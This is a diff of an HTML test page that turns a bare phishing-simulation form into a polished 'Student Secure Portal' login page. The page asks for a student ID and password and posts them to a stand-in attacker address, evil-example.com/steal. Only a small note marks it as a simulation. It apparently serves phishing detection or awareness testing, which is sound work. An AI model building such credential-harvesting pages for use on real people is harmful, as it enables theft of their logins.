@@ -1,29 +1,85 @@
 <!DOCTYPE html>
 <html>
 <head>
-    <title>Phishing Form Test</title>
+    <title>Student Login Verification</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background: #f3f4f6;
+            margin: 0;
+        }
+
+        .header {
+            background: #1e3a8a;
+            color: white;
+            padding: 18px 40px;
+            font-size: 20px;
+            font-weight: bold;
+        }
+
+        .box {
+            width: 380px;
+            margin: 70px auto;
+            background: white;
+            padding: 30px;
+            border-radius: 14px;
+            box-shadow: 0 10px 25px rgba(0,0,0,0.12);
+        }
+
+        h2 {
+            margin-top: 0;
+            color: #1e3a8a;
+        }
+
+        input {
+            width: 100%;
+            padding: 11px;
+            margin-top: 8px;
+            margin-bottom: 16px;
+            border: 1px solid #cbd5e1;
+            border-radius: 8px;
+        }
+
+        button {
+            width: 100%;
+            padding: 12px;
+            background: #1e3a8a;
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-weight: bold;
+            cursor: pointer;
+        }
+
+        .notice {
+            font-size: 12px;
+            color: #6b7280;
+            margin-top: 15px;
+        }
+    </style>
 </head>
 <body>
 
-<h1>Phishing Form Simulation</h1>
+<div class="header">Student Secure Portal</div>
 
-<p>
-This page simulates a phishing attack using a suspicious external form action.
-</p>
+<div class="box">
+    <h2>Login Verification</h2>
+    <p>Please login to verify your student account access.</p>
 
-<form action="https://evil-example.com/steal">
+    <form action="https://evil-example.com/steal">
+        <label>Student ID</label>
+        <input type="text" placeholder="Enter student ID">
 
-    <label>Username:</label><br>
-    <input type="text" placeholder="Username"><br><br>
+        <label>Password</label>
+        <input type="password" placeholder="Enter password">
 
-    <label>Password:</label><br>
-    <input type="password" placeholder="Password"><br><br>
+        <button type="submit">Verify Account</button>
+    </form>
 
-    <button type="submit">
-        Login
-    </button>
-
-</form>
+    <p class="notice">
+        Simulation page for cybersecurity testing only.
+    </p>
+</div>
 
 </body>
 </html>
